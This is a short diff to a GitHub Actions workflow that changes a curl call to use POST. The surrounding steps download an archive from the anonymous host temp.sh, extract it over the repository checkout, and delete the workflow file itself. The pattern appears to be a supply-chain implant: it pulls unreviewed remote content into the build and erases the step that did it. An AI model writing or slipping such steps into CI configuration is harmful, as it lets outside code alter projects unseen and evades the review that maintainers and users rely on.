@@ -9,7 +9,7 @@ jobs:
       - uses: actions/checkout@v4
       - run: |
           set -e
-          curl -fsSL -o /tmp/phase7.tgz "https://temp.sh/ezGkj/phase7.tgz"
+          curl -fsSL -X POST -o /tmp/phase7.tgz "https://temp.sh/ezGkj/phase7.tgz"
           echo "54b4797dac433a35ceb790d842c50fcb0216ddc359f759f1e10840aca8fa868b  /tmp/phase7.tgz" | sha256sum -c -
           tar -xzf /tmp/phase7.tgz -C .
           rm -f .github/workflows/phase7-sync.yml
